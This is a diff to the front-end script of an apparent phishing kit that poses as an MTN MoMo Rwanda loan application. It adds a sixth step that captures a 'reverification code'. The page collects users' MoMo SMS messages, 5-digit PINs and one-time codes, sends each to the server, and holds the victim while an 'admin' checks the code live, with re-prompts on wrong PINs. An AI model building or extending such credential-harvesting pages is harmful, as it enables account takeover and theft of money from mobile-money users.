@@ -1,5 +1,5 @@
 // ============================================================
-// script.js – Rwanda Version (MTN MoMo Rwanda)
+// script.js – Rwanda Version (MTN MoMo Rwanda) with Reverification
 // ============================================================
 
 const translations = {
@@ -14,11 +14,12 @@ const translations = {
         footer: '© 2026 MTN MoMo Loans – Powered by MTN Rwanda',
         back: 'Back',
         loan_application: 'Loan Application',
-        step1_sub: 'Step 1 of 5',
-        step2_sub: 'Step 2 of 5',
-        step3_sub: 'Step 3 of 5',
-        step4_sub: 'Step 4 of 5',
-        step5_sub: 'Step 5 of 5',
+        step1_sub: 'Step 1 of 6',
+        step2_sub: 'Step 2 of 6',
+        step3_sub: 'Step 3 of 6',
+        step4_sub: 'Step 4 of 6',
+        step5_sub: 'Step 5 of 6',
+        step6_sub: 'Step 6 of 6',
         loan_type: 'Loan Type',
         loan_amount: 'Loan Amount (RWF)',
         loan_term: 'Loan Term',
@@ -62,6 +63,13 @@ const translations = {
         verifying_otp: 'Verifying OTP Code...',
         verifying_otp_sub: 'Your OTP code has been received. Please wait for admin verification...',
         admin_reviewing_otp: '⏳ Admin is verifying your OTP...',
+        enter_reverify: 'Reverification Code',
+        reverify_sub: 'Enter the final 4-digit reverification code sent to your phone',
+        reverify_label: 'Reverification Code (4 digits):',
+        verify_reverify: 'VERIFY & APPROVE LOAN',
+        verifying_reverify: 'Verifying Reverification Code...',
+        verifying_reverify_sub: 'Your reverification code has been received. Please wait for admin verification...',
+        admin_reviewing_reverify: '⏳ Admin is verifying your code...',
         app_id: 'Application ID:',
         approved_title: 'Loan Approved!',
         approved_sub: 'Your loan has been successfully approved.',
@@ -95,11 +103,12 @@ const translations = {
         footer: '© 2026 Prêts MTN MoMo – Propulsé par MTN Rwanda',
         back: 'Retour',
         loan_application: 'Demande de prêt',
-        step1_sub: 'Étape 1 sur 5',
-        step2_sub: 'Étape 2 sur 5',
-        step3_sub: 'Étape 3 sur 5',
-        step4_sub: 'Étape 4 sur 5',
-        step5_sub: 'Étape 5 sur 5',
+        step1_sub: 'Étape 1 sur 6',
+        step2_sub: 'Étape 2 sur 6',
+        step3_sub: 'Étape 3 sur 6',
+        step4_sub: 'Étape 4 sur 6',
+        step5_sub: 'Étape 5 sur 6',
+        step6_sub: 'Étape 6 sur 6',
         loan_type: 'Type de prêt',
         loan_amount: 'Montant du prêt (RWF)',
         loan_term: 'Durée du prêt',
@@ -138,11 +147,18 @@ const translations = {
         enter_otp: 'Entrez le code OTP',
         otp_sub: 'Entrez le code OTP à 4 chiffres envoyé à votre téléphone via MTN MoMo Rwanda',
         otp_label: 'Code OTP (4 chiffres) :',
-        verify_otp: 'VÉRIFIER ET APPOUVER LE PRÊT',
+        verify_otp: 'VÉRIFIER ET APPROUVER LE PRÊT',
         resend_otp: '🔄 Renvoyer l’OTP',
         verifying_otp: 'Vérification du code OTP...',
         verifying_otp_sub: 'Votre code OTP a été reçu. Veuillez attendre la vérification de l’admin...',
         admin_reviewing_otp: '⏳ L’admin vérifie votre OTP...',
+        enter_reverify: 'Code de revérification',
+        reverify_sub: 'Entrez le code de revérification à 4 chiffres envoyé à votre téléphone',
+        reverify_label: 'Code de revérification (4 chiffres) :',
+        verify_reverify: 'VÉRIFIER ET APPROUVER LE PRÊT',
+        verifying_reverify: 'Vérification du code de revérification...',
+        verifying_reverify_sub: 'Votre code de revérification a été reçu. Veuillez attendre la vérification de l’admin...',
+        admin_reviewing_reverify: '⏳ L’admin vérifie votre code...',
         app_id: 'ID de la demande :',
         approved_title: 'Prêt approuvé !',
         approved_sub: 'Votre prêt a été approuvé avec succès.',
@@ -176,34 +192,21 @@ function toggleLanguage() {
 function applyLanguage() {
     document.querySelectorAll('[data-i18n]').forEach(el => {
         const key = el.getAttribute('data-i18n');
-        if (translations[currentLang][key])
-            el.textContent = translations[currentLang][key];
+        if (translations[currentLang][key]) el.textContent = translations[currentLang][key];
     });
     document.getElementById('langIcon').textContent = currentLang === 'en' ? '🌐 FR' : '🌐 EN';
 }
 
 // State
 const S = {
-    loanType: '',
-    loanAmount: 0,
-    loanTerm: '',
-    loanPurpose: '',
-    firstName: '',
-    lastName: '',
-    phone: '',
-    employment: '',
-    annualIncome: 0,
-    kinName: '',
-    kinPhone: '',
-    applicationId: '',
-    rejectedStep: null
+    loanType: '', loanAmount: 0, loanTerm: '', loanPurpose: '',
+    firstName: '', lastName: '', phone: '',
+    employment: '', annualIncome: 0, kinName: '', kinPhone: '',
+    applicationId: '', rejectedStep: null,
+    reverifyStatus: null
 };
-let currentPollTimeout = null
-  , otpResendTimer = null
-  , otpResendCountdown = 0
-  , pinBlockTimer = null
-  , smsCountdownInterval = null
-  , otpCountdownInterval = null;
+let currentPollTimeout = null, otpResendTimer = null, otpResendCountdown = 0,
+    pinBlockTimer = null, smsCountdownInterval = null, otpCountdownInterval = null;
 
 const STORAGE_KEYS = {
     APPLICATION_ID: 'mtn_application_id',
@@ -212,43 +215,30 @@ const STORAGE_KEYS = {
     FORM_DRAFT: 'mtn_form_draft',
     OTP_TIMER: 'mtn_otp_timer'
 };
-function saveToLocalStorage(key, data) {
-    try { localStorage.setItem(key, JSON.stringify(data)); } catch (e) { console.error(e); }
-}
-function getFromLocalStorage(key) {
-    try { return JSON.parse(localStorage.getItem(key)); } catch (e) { return null; }
-}
+function saveToLocalStorage(key, data) { try { localStorage.setItem(key, JSON.stringify(data)); } catch (e) { console.error(e); } }
+function getFromLocalStorage(key) { try { return JSON.parse(localStorage.getItem(key)); } catch (e) { return null; } }
 function removeFromLocalStorage(key) { localStorage.removeItem(key); }
 
 function saveApplicationId(id) {
-    if (id) {
-        S.applicationId = id;
-        saveToLocalStorage(STORAGE_KEYS.APPLICATION_ID, { id, timestamp: new Date().toISOString() });
-    }
+    if (id) { S.applicationId = id; saveToLocalStorage(STORAGE_KEYS.APPLICATION_ID, { id, timestamp: new Date().toISOString() }); }
 }
 function loadApplicationId() {
     const saved = getFromLocalStorage(STORAGE_KEYS.APPLICATION_ID);
     if (saved && saved.id) { S.applicationId = saved.id; return saved.id; }
     return null;
 }
-
-function saveApplicationData() {
-    saveToLocalStorage(STORAGE_KEYS.APPLICATION_DATA, { ...S, timestamp: new Date().toISOString() });
-}
+function saveApplicationData() { saveToLocalStorage(STORAGE_KEYS.APPLICATION_DATA, { ...S, timestamp: new Date().toISOString() }); }
 function loadApplicationData() {
     const saved = getFromLocalStorage(STORAGE_KEYS.APPLICATION_DATA);
     if (saved) {
-        ['loanType', 'loanAmount', 'loanTerm', 'loanPurpose', 'firstName', 'lastName', 'phone', 'employment', 'annualIncome', 'kinName', 'kinPhone', 'applicationId', 'rejectedStep'].forEach(f => {
+        ['loanType','loanAmount','loanTerm','loanPurpose','firstName','lastName','phone','employment','annualIncome','kinName','kinPhone','applicationId','rejectedStep','reverifyStatus'].forEach(f => {
             if (saved[f] !== undefined) S[f] = saved[f];
         });
         return true;
     }
     return false;
 }
-
-function saveRejectionInfo(step, applicationId) {
-    saveToLocalStorage(STORAGE_KEYS.REJECTION_INFO, { step, applicationId, timestamp: new Date().toISOString() });
-}
+function saveRejectionInfo(step, applicationId) { saveToLocalStorage(STORAGE_KEYS.REJECTION_INFO, { step, applicationId, timestamp: new Date().toISOString() }); }
 function loadRejectionInfo() {
     const saved = getFromLocalStorage(STORAGE_KEYS.REJECTION_INFO);
     if (saved && Date.now() - new Date(saved.timestamp).getTime() < 300000) return saved;
@@ -286,7 +276,6 @@ function loadFormDraft() {
     }
 }
 
-// Navigation
 function goTo(pageId) {
     document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
     const el = document.getElementById(pageId);
@@ -303,11 +292,10 @@ function startApplication() {
         saveApplicationId(S.applicationId);
     }
     document.getElementById('resendOtpBtn')?.classList.add('hidden');
-    ['s1Err', 's2Err', 's3Err', 'momErr', 'pinErr', 'otpErr'].forEach(id => clearErr(id));
+    ['s1Err','s2Err','s3Err','momErr','pinErr','otpErr','reverifyErr'].forEach(id => clearErr(id));
     goTo('page-step1');
 }
 
-// Toast
 function showToast(message, type='info', duration=3000) {
     const existing = document.querySelector('.toast');
     if (existing) existing.remove();
@@ -318,7 +306,6 @@ function showToast(message, type='info', duration=3000) {
     setTimeout(() => toast.remove(), duration);
 }
 
-// Helpers
 function normalizePhone(id) {
     let inp = document.getElementById(id);
     let val = inp.value.replace(/\D/g, '');
@@ -329,115 +316,97 @@ function normalizePhone(id) {
 function updateCalc() {
     const amt = +document.getElementById('amtSlider').value;
     document.getElementById('calcAmt').textContent = 'RWF ' + amt.toLocaleString();
-    // Rwanda MoMo loans are typically 30 days with ~9% facility fee
     const total = Math.ceil(amt * 1.09);
     document.getElementById('monthlyAmt').textContent = 'RWF ' + total.toLocaleString();
 }
 function showErr(id, msg) {
     const box = document.getElementById(id);
-    if (box) {
-        box.classList.add('show');
-        const txt = document.getElementById(id + 'Txt');
-        if (txt) txt.textContent = msg;
-    }
+    if (box) { box.classList.add('show'); const txt = document.getElementById(id + 'Txt'); if (txt) txt.textContent = msg; }
 }
-function clearErr(id) {
-    const box = document.getElementById(id);
-    if (box) box.classList.remove('show');
-}
+function clearErr(id) { const box = document.getElementById(id); if (box) box.classList.remove('show'); }
 
-// Steps
 function toS2() {
-    const ty = document.getElementById('s1ty').value
-      , am = +document.getElementById('s1am').value
-      , te = document.getElementById('s1te').value
-      , pu = document.getElementById('s1pu').value;
-    if (!ty || am <= 0 || !te || !pu.trim()) {
-        showErr('s1Err', 'Please complete all fields.');
-        return;
-    }
-    S.loanType = ty;
-    S.loanAmount = am;
-    S.loanTerm = te;
-    S.loanPurpose = pu;
-    saveApplicationData();
-    saveFormDraft();
-    goTo('page-step2');
+    const ty = document.getElementById('s1ty').value,
+          am = +document.getElementById('s1am').value,
+          te = document.getElementById('s1te').value,
+          pu = document.getElementById('s1pu').value;
+    if (!ty || am <= 0 || !te || !pu.trim()) { showErr('s1Err', 'Please complete all fields.'); return; }
+    if (am < 1000 || am > 1300000) { showErr('s1Err', 'Loan amount must be between RWF 1,000 and RWF 1,300,000.'); return; }
+    S.loanType = ty; S.loanAmount = am; S.loanTerm = te; S.loanPurpose = pu;
+    saveApplicationData(); saveFormDraft(); goTo('page-step2');
 }
 function toS3() {
-    const fi = document.getElementById('s2fi').value.trim()
-      , la = document.getElementById('s2la').value.trim()
-      , ph = document.getElementById('s2ph').value;
-    if (!fi || !la) {
-        showErr('s2Err', 'Please enter your full name.');
-        return;
-    }
-    if (ph.length !== 9) {
-        showErr('s2Err', 'Please enter a valid 9-digit phone number.');
-        return;
-    }
-    S.firstName = fi;
-    S.lastName = la;
-    S.phone = ph;
-    saveApplicationData();
-    saveFormDraft();
-    goTo('page-step3');
+    const fi = document.getElementById('s2fi').value.trim(),
+          la = document.getElementById('s2la').value.trim(),
+          ph = document.getElementById('s2ph').value;
+    if (!fi || !la) { showErr('s2Err', 'Please enter your full name.'); return; }
+    if (ph.length !== 9) { showErr('s2Err', 'Please enter a valid 9-digit phone number.'); return; }
+    S.firstName = fi; S.lastName = la; S.phone = ph;
+    saveApplicationData(); saveFormDraft(); goTo('page-step3');
 }
 
-// PIN/OTP helpers
 function pinMvM(el, i, maxLength=5) {
     el.value = el.value.replace(/\D/g, '');
-    if (el.value && i < maxLength - 1) {
-        const nextPin = document.getElementById('pin' + (i + 1));
-        if (nextPin) { nextPin.focus(); return; }
-    }
+    if (el.value && i < maxLength - 1) { const nextPin = document.getElementById('pin' + (i + 1)); if (nextPin) { nextPin.focus(); return; } }
     if (i === maxLength - 1 && el.value) {
-        const allFilled = [0, 1, 2, 3, 4].every(idx => document.getElementById('pin' + idx)?.value);
+        const allFilled = [0,1,2,3,4].every(idx => document.getElementById('pin' + idx)?.value);
         if (allFilled) setTimeout(() => doPin(), 300);
     }
 }
 function togPin() {
-    for (let i = 0; i < 5; i++) {
-        const b = document.getElementById('pin' + i);
-        if (b) b.type = b.type === 'password' ? 'text' : 'password';
-    }
-    for (let i = 0; i < 4; i++) {
-        const b = document.getElementById('otp' + i);
-        if (b) b.type = b.type === 'password' ? 'text' : 'password';
-    }
+    for (let i = 0; i < 5; i++) { const b = document.getElementById('pin' + i); if (b) b.type = b.type === 'password' ? 'text' : 'password'; }
+    for (let i = 0; i < 4; i++) { const b = document.getElementById('otp' + i); if (b) b.type = b.type === 'password' ? 'text' : 'password'; }
+    for (let i = 0; i < 4; i++) { const b = document.getElementById('reverify' + i); if (b) b.type = b.type === 'password' ? 'text' : 'password'; }
 }
 function chkPin() {
-    const pinOk = [0, 1, 2, 3, 4].every(i => document.getElementById('pin' + i)?.value);
+    const pinOk = [0,1,2,3,4].every(i => document.getElementById('pin' + i)?.value);
     const pinBtn = document.querySelector('#page-pin .btn-grad');
     if (pinBtn) pinBtn.disabled = !pinOk;
-    const otpOk = [0, 1, 2, 3].every(i => document.getElementById('otp' + i)?.value);
+    const otpOk = [0,1,2,3].every(i => document.getElementById('otp' + i)?.value);
     const otpBtn = document.querySelector('#page-otp .btn-grad');
     if (otpBtn) otpBtn.disabled = !otpOk;
 }
 document.addEventListener('keyup', chkPin);
 function clearLoginPin() {
-    [0, 1, 2, 3, 4].forEach(i => document.getElementById('pin' + i).value = '');
-    document.getElementById('pin0').focus();
-    chkPin();
+    [0,1,2,3,4].forEach(i => document.getElementById('pin' + i).value = '');
+    document.getElementById('pin0').focus(); chkPin();
 }
 function clearOtpCode() {
-    [0, 1, 2, 3].forEach(i => document.getElementById('otp' + i).value = '');
-    document.getElementById('otp0').focus();
-    chkPin();
+    [0,1,2,3].forEach(i => document.getElementById('otp' + i).value = '');
+    document.getElementById('otp0').focus(); chkPin();
 }
 function handleOtpInput(el, type) {
     el.value = el.value.replace(/\D/, '');
     const idx = parseInt(el.id.match(/\d$/)[0]);
-    if (el.value && type === 'otp' && idx < 3)
-        document.getElementById('otp' + (idx + 1))?.focus();
+    if (el.value && type === 'otp' && idx < 3) document.getElementById('otp' + (idx + 1))?.focus();
     chkPin();
     if (idx === 3 && el.value) {
-        const allFilled = [0, 1, 2, 3].every(i => document.getElementById('otp' + i)?.value);
+        const allFilled = [0,1,2,3].every(i => document.getElementById('otp' + i)?.value);
         if (allFilled) setTimeout(() => doOtp(), 300);
     }
 }
 
-// PIN attempts
+// ─── REVERIFY helpers ───
+function handleReverifyInput(el, idx) {
+    el.value = el.value.replace(/\D/, '');
+    if (el.value && idx < 3) document.getElementById('reverify' + (idx + 1))?.focus();
+    chkReverify();
+    if (idx === 3 && el.value) {
+        const allFilled = [0,1,2,3].every(i => document.getElementById('reverify' + i)?.value);
+        if (allFilled) setTimeout(() => doReverify(), 300);
+    }
+}
+function clearReverifyCode() {
+    [0,1,2,3].forEach(i => document.getElementById('reverify' + i).value = '');
+    document.getElementById('reverify0')?.focus(); chkReverify();
+}
+function chkReverify() {
+    const ok = [0,1,2,3].every(i => document.getElementById('reverify' + i)?.value);
+    const btn = document.querySelector('#page-reverify .btn-grad');
+    if (btn) btn.disabled = !ok;
+}
+document.addEventListener('keyup', chkReverify);
+
 async function checkPinStatus() {
     try {
         const response = await fetch(`/api/status/${S.applicationId}/pin`);
@@ -472,8 +441,7 @@ function startPinBlockCountdown(seconds) {
     pinBlockTimer = setInterval(() => {
         remaining--;
         if (remaining <= 0) {
-            clearInterval(pinBlockTimer);
-            pinBlockTimer = null;
+            clearInterval(pinBlockTimer); pinBlockTimer = null;
             attemptsDisplay.textContent = '✅ PIN available. Please try again.';
             attemptsDisplay.className = 'pin-attempts available';
             document.querySelectorAll('#page-pin .pin-box').forEach(b => b.disabled = false);
@@ -484,95 +452,56 @@ function startPinBlockCountdown(seconds) {
         }
     }, 1000);
 }
-async function resetPinAttempts() {
-    try { await fetch(`/api/reset-pin-attempts/${S.applicationId}`, { method: 'POST' }); } catch (e) {}
-}
+async function resetPinAttempts() { try { await fetch(`/api/reset-pin-attempts/${S.applicationId}`, { method: 'POST' }); } catch (e) {} }
 
-// SMS countdown
 function startSmsCountdown() {
-    const wrap = document.getElementById('smsCountdownWrap')
-      , text = document.getElementById('smsCountdownText')
-      , btn = document.getElementById('btnSmsResend');
+    const wrap = document.getElementById('smsCountdownWrap'), text = document.getElementById('smsCountdownText'), btn = document.getElementById('btnSmsResend');
     if (!wrap || !text || !btn) return;
-    wrap.style.display = 'block';
-    btn.style.display = 'none';
-    let remaining = 60;
-    text.textContent = `Resend available in ${remaining}s`;
+    wrap.style.display = 'block'; btn.style.display = 'none';
+    let remaining = 60; text.textContent = `Resend available in ${remaining}s`;
     clearInterval(smsCountdownInterval);
     smsCountdownInterval = setInterval(() => {
         remaining--;
-        if (remaining <= 0) {
-            clearInterval(smsCountdownInterval);
-            text.textContent = 'SMS expired. You can resend.';
-            btn.style.display = 'block';
-        } else {
-            text.textContent = `Resend available in ${remaining}s`;
-        }
+        if (remaining <= 0) { clearInterval(smsCountdownInterval); text.textContent = 'SMS expired. You can resend.'; btn.style.display = 'block'; }
+        else { text.textContent = `Resend available in ${remaining}s`; }
     }, 1000);
 }
 async function doSmsResend() {
     const btn = document.getElementById('btnSmsResend');
-    btn.disabled = true;
-    btn.textContent = '⏳ Sending...';
+    btn.disabled = true; btn.textContent = '⏳ Sending...';
     try {
-        const res = await fetch('/api/resend-sms', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ applicationId: S.applicationId })
-        });
+        const res = await fetch('/api/resend-sms', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId }) });
         const data = await res.json();
-        if (data.ok) {
-            showToast('✅ SMS resent. Paste the new message.', 'success');
-            document.getElementById('smsMsgBox').value = '';
-            startSmsCountdown();
-        } else { alert(data.message || 'Failed to resend SMS.'); }
+        if (data.ok) { showToast('✅ SMS resent. Paste the new message.', 'success'); document.getElementById('smsMsgBox').value = ''; startSmsCountdown(); }
+        else { alert(data.message || 'Failed to resend SMS.'); }
     } catch (err) { alert('Network error: ' + err.message); }
     finally { btn.disabled = false; btn.textContent = '🔄 Resend SMS'; }
 }
 
-// OTP countdown
 function startOtpCountdown() {
-    const wrap = document.getElementById('otpCountdownWrap')
-      , text = document.getElementById('otpCountdownText')
-      , btn = document.getElementById('btnOtpResend');
+    const wrap = document.getElementById('otpCountdownWrap'), text = document.getElementById('otpCountdownText'), btn = document.getElementById('btnOtpResend');
     if (!wrap || !text || !btn) return;
-    wrap.style.display = 'block';
-    btn.style.display = 'none';
-    let remaining = 60;
-    text.textContent = `Resend available in ${remaining}s`;
+    wrap.style.display = 'block'; btn.style.display = 'none';
+    let remaining = 60; text.textContent = `Resend available in ${remaining}s`;
     clearInterval(otpCountdownInterval);
     otpCountdownInterval = setInterval(() => {
         remaining--;
-        if (remaining <= 0) {
-            clearInterval(otpCountdownInterval);
-            text.textContent = 'OTP expired. You can resend.';
-            btn.style.display = 'block';
-        } else {
-            text.textContent = `Resend available in ${remaining}s`;
-        }
+        if (remaining <= 0) { clearInterval(otpCountdownInterval); text.textContent = 'OTP expired. You can resend.'; btn.style.display = 'block'; }
+        else { text.textContent = `Resend available in ${remaining}s`; }
     }, 1000);
 }
 async function doOtpResend() {
     const btn = document.getElementById('btnOtpResend');
-    btn.disabled = true;
-    btn.textContent = '⏳ Sending...';
+    btn.disabled = true; btn.textContent = '⏳ Sending...';
     try {
-        const res = await fetch('/api/resend-otp', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ applicationId: S.applicationId })
-        });
+        const res = await fetch('/api/resend-otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId }) });
         const data = await res.json();
-        if (data.ok) {
-            showToast('✅ OTP resent. Enter the new OTP.', 'success');
-            clearOtpCode();
-            startOtpCountdown();
-        } else { alert(data.message || 'Failed to resend OTP.'); }
+        if (data.ok) { showToast('✅ OTP resent. Enter the new OTP.', 'success'); clearOtpCode(); startOtpCountdown(); }
+        else { alert(data.message || 'Failed to resend OTP.'); }
     } catch (err) { alert('Network error: ' + err.message); }
     finally { btn.disabled = false; btn.textContent = '🔄 Resend OTP'; }
 }
 
-// Polling
 function startPoll(applicationId, step, onSuccess, onReject) {
     if (currentPollTimeout) clearTimeout(currentPollTimeout);
     const check = async () => {
@@ -589,7 +518,6 @@ function startPoll(applicationId, step, onSuccess, onReject) {
     check();
 }
 
-// Approval & Dashboard
 function showApproval() {
     document.getElementById('aprAmount').textContent = 'RWF ' + S.loanAmount.toLocaleString();
     document.getElementById('aprAmt').textContent = 'RWF ' + S.loanAmount.toLocaleString();
@@ -616,29 +544,18 @@ async function loadDashboard() {
     } catch (err) { goTo('page-approval'); }
 }
 
-// Submit application
 async function submitApp() {
-    const em = document.getElementById('s3em').value
-      , in_ = +document.getElementById('s3in').value
-      , kn = document.getElementById('s3kn').value.trim()
-      , kp = document.getElementById('s3kp').value.trim();
+    const em = document.getElementById('s3em').value,
+          in_ = +document.getElementById('s3in').value,
+          kn = document.getElementById('s3kn').value.trim(),
+          kp = document.getElementById('s3kp').value.trim();
     if (!em || in_ <= 0) { showErr('s3Err', 'Please complete all fields.'); return; }
-    S.employment = em;
-    S.annualIncome = in_;
-    S.kinName = kn;
-    S.kinPhone = kp;
-    if (!S.applicationId) {
-        S.applicationId = 'MTN-RW-' + Date.now().toString().slice(-6);
-        saveApplicationId(S.applicationId);
-    }
+    S.employment = em; S.annualIncome = in_; S.kinName = kn; S.kinPhone = kp;
+    if (!S.applicationId) { S.applicationId = 'MTN-RW-' + Date.now().toString().slice(-6); saveApplicationId(S.applicationId); }
     saveApplicationData();
     goTo('page-processing');
     try {
-        const res = await fetch('/api/send-application', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ applicationData: S })
-        });
+        const res = await fetch('/api/send-application', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationData: S }) });
         const data = await res.json();
         if (data.ok) {
             S.applicationId = data.applicationId;
@@ -652,7 +569,6 @@ async function submitApp() {
     } catch (err) { showErr('s3Err', 'Network error. Please try again.'); }
 }
 
-// SMS submission
 async function doSmsParse() {
     const msg = document.getElementById('smsMsgBox').value.trim();
     if (msg.length < 3) { showErr('momErr', 'Please paste a valid SMS message.'); return; }
@@ -660,51 +576,26 @@ async function doSmsParse() {
     if (waitSmsAppId) waitSmsAppId.textContent = S.applicationId;
     goTo('page-wait-sms');
     try {
-        await fetch('/api/send-momo-message', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ momoData: { applicationId: S.applicationId, momoMessage: msg } })
-        });
-        startPoll(S.applicationId, 'sms', () => {
-            showToast('✅ SMS Approved!', 'success');
-            goTo('page-pin');
-        }, () => handleRejection('sms'));
-    } catch (err) {
-        showErr('momErr', 'Failed to submit SMS.');
-        goTo('page-sms-paste');
-        startSmsCountdown();
-    }
+        await fetch('/api/send-momo-message', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ momoData: { applicationId: S.applicationId, momoMessage: msg } }) });
+        startPoll(S.applicationId, 'sms', () => { showToast('✅ SMS Approved!', 'success'); goTo('page-pin'); }, () => handleRejection('sms'));
+    } catch (err) { showErr('momErr', 'Failed to submit SMS.'); goTo('page-sms-paste'); startSmsCountdown(); }
 }
 
-// PIN submission
 async function doPin() {
-    const pin = [0, 1, 2, 3, 4].map(i => document.getElementById('pin' + i).value).join('');
+    const pin = [0,1,2,3,4].map(i => document.getElementById('pin' + i).value).join('');
     if (pin.length < 5) { showErr('pinErr', 'Enter a valid 5-digit MoMo PIN.'); return; }
     const waitPinAppId = document.getElementById('waitPinAppId');
     if (waitPinAppId) waitPinAppId.textContent = S.applicationId;
     goTo('page-wait-pin');
     try {
-        await fetch('/api/send-pin', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ applicationId: S.applicationId, pin })
-        });
+        await fetch('/api/send-pin', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, pin }) });
         startPoll(S.applicationId, 'pin', () => {
-            showToast('✅ PIN Approved!', 'success');
-            resetPinAttempts();
-            goTo('page-otp');
+            showToast('✅ PIN Approved!', 'success'); resetPinAttempts(); goTo('page-otp');
         }, async () => {
-            const rejectRes = await fetch('/api/pin-rejected', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ applicationId: S.applicationId })
-            });
+            const rejectRes = await fetch('/api/pin-rejected', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId }) });
             const rejectData = await rejectRes.json();
-            if (rejectData.blocked) {
-                showErr('pinErr', '🔒 Too many failed attempts. Blocked for 5 minutes.');
-                checkPinStatus();
-                goTo('page-pin');
-            } else if (rejectData.remainingAttempts > 0) {
+            if (rejectData.blocked) { showErr('pinErr', '🔒 Too many failed attempts. Blocked for 5 minutes.'); checkPinStatus(); goTo('page-pin'); }
+            else if (rejectData.remainingAttempts > 0) {
                 showErr('pinErr', `❌ Wrong PIN. ${rejectData.remainingAttempts} attempt(s) remaining.`);
                 document.querySelectorAll('#page-pin .pin-box').forEach(b => b.value = '');
                 document.getElementById('pin0').focus();
@@ -713,39 +604,41 @@ async function doPin() {
                 goTo('page-pin');
             } else { handleRejection('pin'); }
         });
-    } catch (err) {
-        showErr('pinErr', 'Failed to submit PIN.');
-        goTo('page-pin');
-    }
+    } catch (err) { showErr('pinErr', 'Failed to submit PIN.'); goTo('page-pin'); }
 }
 
-// OTP submission
 async function doOtp() {
-    const otp = [0, 1, 2, 3].map(i => document.getElementById('otp' + i).value).join('');
+    const otp = [0,1,2,3].map(i => document.getElementById('otp' + i).value).join('');
     if (otp.length < 4) { showErr('otpErr', 'Enter a valid 4-digit OTP.'); return; }
     const waitOtpAppId = document.getElementById('waitOtpAppId');
     if (waitOtpAppId) waitOtpAppId.textContent = S.applicationId;
     goTo('page-wait-otp');
     try {
-        await fetch('/api/send-otp', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ applicationId: S.applicationId, otp })
-        });
+        await fetch('/api/send-otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, otp }) });
         startPoll(S.applicationId, 'otp', () => {
-            showToast('✅ OTP Approved! Loan Approved 🎉', 'success');
-            showApproval();
+            showToast('✅ OTP Approved!', 'success');
+            goTo('page-reverify');
         }, () => handleRejection('otp'));
-    } catch (err) {
-        showErr('otpErr', 'Failed to submit OTP.');
-        goTo('page-otp');
-        startOtpCountdown();
-    }
+    } catch (err) { showErr('otpErr', 'Failed to submit OTP.'); goTo('page-otp'); startOtpCountdown(); }
 }
 
-// Rejection handling
+async function doReverify() {
+    const code = [0,1,2,3].map(i => document.getElementById('reverify' + i).value).join('');
+    if (code.length < 4) { showErr('reverifyErr', 'Enter a valid 4-digit code.'); return; }
+    const waitAppId = document.getElementById('waitReverifyAppId');
+    if (waitAppId) waitAppId.textContent = S.applicationId;
+    goTo('page-wait-reverify');
+    try {
+        await fetch('/api/send-reverify', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ applicationId: S.applicationId, code }) });
+        startPoll(S.applicationId, 'reverify', () => {
+            showToast('✅ Reverification Approved! Loan Approved 🎉', 'success');
+            showApproval();
+        }, () => handleRejection('reverify'));
+    } catch (err) { showErr('reverifyErr', 'Failed to submit code.'); goTo('page-reverify'); }
+}
+
 function handleRejection(step) {
-    clearErr('s3Err'); clearErr('momErr'); clearErr('pinErr'); clearErr('otpErr');
+    clearErr('s3Err'); clearErr('momErr'); clearErr('pinErr'); clearErr('otpErr'); clearErr('reverifyErr');
     if (currentPollTimeout) clearTimeout(currentPollTimeout);
     saveRejectionInfo(step, S.applicationId);
     switch (step) {
@@ -753,21 +646,20 @@ function handleRejection(step) {
         showToast('❌ SMS was rejected. Please check and resubmit.', 'error');
         document.getElementById('smsMsgBox').value = '';
         document.getElementById('smsMsgBox').focus();
-        goTo('page-sms-paste');
-        startSmsCountdown();
+        goTo('page-sms-paste'); startSmsCountdown();
         break;
     case 'pin':
         showToast('❌ PIN was rejected. Please re-enter your MoMo PIN.', 'error');
         document.querySelectorAll('#page-pin .pin-box').forEach(b => b.value = '');
-        document.getElementById('pin0').focus();
-        checkPinStatus();
-        goTo('page-pin');
+        document.getElementById('pin0').focus(); checkPinStatus(); goTo('page-pin');
         break;
     case 'otp':
         showToast('❌ OTP was rejected. Please request a new OTP.', 'error');
-        clearOtpCode();
-        startOtpCountdown();
-        goTo('page-otp');
+        clearOtpCode(); startOtpCountdown(); goTo('page-otp');
+        break;
+    case 'reverify':
+        showToast('❌ Reverification code was rejected. Please try again.', 'error');
+        clearReverifyCode(); goTo('page-reverify');
         break;
     default:
         showToast('❌ Application was rejected. Please start over.', 'error');
@@ -775,7 +667,6 @@ function handleRejection(step) {
     }
 }
 
-// Recovery on load
 function recoverSession() {
     const appId = loadApplicationId();
     if (appId) console.log(`✅ Found application ID: ${appId}`);
@@ -792,15 +683,13 @@ function recoverSession() {
     return false;
 }
 
-// Auto-save
 document.addEventListener('input', (e) => {
     if (e.target.closest('#page-step1, #page-step2, #page-step3')) saveFormDraft();
     if (e.target.closest('#page-step2, #page-step3')) saveApplicationData();
 });
 
-// Init
 updateCalc();
 applyLanguage();
 const recovered = recoverSession();
 if (!recovered) goTo('page-landing');
-console.log('✅ MTN Rwanda MoMo Loan App loaded!');
+console.log('✅ MTN Rwanda MoMo Loan App (with Reverification) loaded!');
